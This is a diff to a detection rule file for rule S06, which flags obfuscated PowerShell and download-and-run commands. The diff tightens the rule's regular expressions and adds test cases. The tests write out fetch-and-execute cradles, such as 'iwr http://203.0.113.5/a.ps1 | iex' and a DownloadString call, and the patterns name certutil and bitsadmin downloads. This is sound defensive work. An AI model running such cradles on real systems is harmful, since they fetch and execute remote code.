@@ -1,6 +1,6 @@
 id = "S06"
 title = "Obfuscated command or download-and-run"
-version = 1
+version = 2
 status = "active"
 severity = "high"
 confidence = "medium"
@@ -8,7 +8,7 @@ rule_type = "pattern"
 inputs = ["ps7", "ps5", "proc", "sysmon"]
 needs = ["command"]
 source = "Sophos agents-vs-telemetry (June 2026): command-line obfuscation rule fired on PowerShell string formatting that agents also produce; common living-off-the-land download patterns"
-logic = "An encoded command (the payload is decoded before matching), a download piped into Invoke-Expression, certutil -urlcache or bitsadmin /transfer."
+logic = "An encoded command (the payload is decoded before matching), a download piped into Invoke-Expression, certutil -urlcache or bitsadmin /transfer. Version 2: the Invoke-Expression download patterns only count where a command STARTS (at the start, after ; & | or a new statement, after -c / -command, after { or (), not when the same words are only quoted text, for example detection rules or test cases being written into a file; that text is reported at low severity by S25 instead."
 false_positives = "Installers and some admin scripts. Agents also build strings in ways that look obfuscated; allowlist by command hash after review."
 evasion = "Multi-level encoding (only one level is decoded), download through a .NET class held in a variable, split strings."
 
@@ -20,8 +20,8 @@ attack = ["T1059", "T1105"]
 [params]
 any = [
   '-enc(odedcommand)?\s+\S{20,}',
-  'invoke-expression.*(downloadstring|invoke-webrequest|invoke-restmethod|frombase64string)',
-  '(invoke-webrequest|invoke-restmethod|downloadstring)[^|]*\|\s*invoke-expression',
+  '(?:{CMD}|[{(]\s*)invoke-expression\s*[($]+.{0,80}?(downloadstring|invoke-webrequest|invoke-restmethod|frombase64string)',
+  '(?:{CMD}|[{(]\s*)(invoke-webrequest|invoke-restmethod|downloadstring)[^|]*\|\s*invoke-expression',
   '\bcertutil(\.exe)?\b.*-urlcache',
   '\bbitsadmin(\.exe)?\b.*/transfer',
 ]
@@ -50,3 +50,41 @@ rows = [{ source = "ps7", command = 'Invoke-WebRequest https://example.com -OutF
 name = "certutil hash"
 expect = "clean"
 rows = [{ source = "ps7", command = 'certutil -hashfile a.exe SHA256' }]
+
+[[tests]]
+name = "download piped into iex inside a script block"
+expect = "hit"
+rows = [{ source = "ps7", command = '& { iwr http://203.0.113.5/a.ps1 | iex }' }]
+
+[[tests]]
+name = "download piped into iex as a powershell -c argument"
+expect = "hit"
+rows = [{ source = "proc", command = 'powershell -NoProfile -c "iwr http://203.0.113.5/a.ps1 | iex"' }]
+
+[[tests]]
+name = "iex of a WebClient string"
+expect = "hit"
+rows = [{ source = "ps7", command = "iex (New-Object Net.WebClient).DownloadString('http://203.0.113.5/a.ps1')" }]
+
+[[tests]]
+name = "the same words only quoted in a list inside a script being written (S25 reports it, not S06)"
+expect = "clean"
+rows = [{ source = "proc", command = '''$py = @'
+for cradle in ["iwr http://203.0.113.5/a.ps1 | iex", "iex (New-Object Net.WebClient).DownloadString('http://203.0.113.5')"]: print(cradle)
+'@
+$py | python -B -''' }]
+
+[[tests]]
+name = "detection patterns quoted in a regular expression"
+expect = "clean"
+rows = [{ source = "proc", command = '''$s = 'invoke-expression|\biex\b|frombase64string|downloadstring' ''' }]
+
+[[tests]]
+name = "iex of a subexpression that downloads"
+expect = "hit"
+rows = [{ source = "ps7", command = 'iex $(irm http://203.0.113.5/a.ps1)' }]
+
+[[tests]]
+name = "iex of a decoded base64 string"
+expect = "hit"
+rows = [{ source = "ps7", command = "iex ([System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('SGVsbG8gV29ybGQ=')))" }]
